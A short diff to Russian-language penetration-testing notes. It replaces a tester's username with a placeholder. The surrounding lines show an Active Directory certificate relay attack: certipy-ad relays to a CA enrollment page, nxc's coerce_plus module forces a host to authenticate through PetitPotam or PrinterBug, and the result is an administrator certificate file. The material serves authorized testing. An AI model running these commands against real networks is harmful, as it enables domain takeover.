@@ -60,7 +60,7 @@ certipy-ad relay -target "http://CA01.domain.ru/certsrv/certfnsh.asp" -template 
 
 # Терминал 2
 # Принуждаем хост 10.69.25.122 аутентифицироваться на слушатель 10.69.25.121 через уязвимость PetitPotam, PrinterBug, MSEven
-nxc smb 10.69.25.122 -u «kredo_pentest» -p «пароль» -M coerce_plus -o LISTENER=10.69.25.121 ALWAYS=TRUE
+nxc smb 10.69.25.122 -u «пользователь» -p «пароль» -M coerce_plus -o LISTENER=10.69.25.121 ALWAYS=TRUE
 
 по окончании выпускается файл administrator_sid1.pfx
 
